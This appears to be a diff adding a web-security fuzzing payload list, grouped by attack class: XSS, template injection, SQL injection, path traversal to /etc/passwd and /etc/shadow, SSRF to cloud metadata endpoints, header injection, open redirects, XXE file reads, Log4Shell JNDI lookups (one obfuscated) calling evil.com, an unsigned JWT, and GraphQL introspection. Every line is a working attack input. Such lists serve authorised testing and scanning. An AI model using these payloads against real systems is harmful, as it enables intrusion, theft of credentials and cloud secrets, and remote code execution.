@@ -1,0 +1,85 @@
+# XSS
+<script>alert(1)</script>
+<img src=x onerror=alert(1)>
+<svg onload=alert(1)>
+javascript:alert(1)
+"><script>alert(1)</script>
+'><img src=x onerror=alert(1)>
+{{7*7}}
+${7*7}
+#{7*7}
+
+# SSTI
+{{config}}
+{{self.__dict__}}
+{{''.class.mro()[1].subclasses()}}
+<%=7*7%>
+${7*7}
+#{7*7}
+*{7*7}
+@{7*7}
+
+# SQLi
+'
+''
+`
+')
+'))
+' OR '1'='1
+' OR 1=1--
+1' AND SLEEP(5)--
+1; SELECT SLEEP(5)--
+1 UNION SELECT NULL--
+' UNION SELECT NULL,NULL--
+
+# Path traversal
+../
+../../
+../../../
+....//
+..%2F
+%2e%2e%2f
+..%252F
+/etc/passwd
+/etc/shadow
+/windows/win.ini
+../../../../etc/passwd
+
+# SSRF
+http://127.0.0.1/
+http://localhost/
+http://169.254.169.254/
+http://169.254.169.254/latest/meta-data/
+http://[::1]/
+http://0/
+http://2130706433/
+http://0177.0.0.1/
+http://metadata.google.internal/
+http://100.100.100.200/latest/meta-data/
+
+# CRLF / Header injection
+%0d%0aX-Injected: test
+%0a%0dX-Injected: test
+\r\nX-Injected: test
+
+# Open redirect
+https://evil.com
+//evil.com
+/\\evil.com
+///evil.com
+https:evil.com
+\/\/evil.com
+
+# XXE
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo>&xxe;</foo>
+
+# Log4Shell
+${jndi:ldap://evil.com/a}
+${${::-j}${::-n}${::-d}${::-i}:${::-l}${::-d}${::-a}${::-p}://evil.com/a}
+
+# JWT none alg
+eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiIxMjM0NTY3ODkwIn0.
+
+# GraphQL
+{"query":"{ __schema { types { name } } }"}
+{"query":"query { __typename }"}
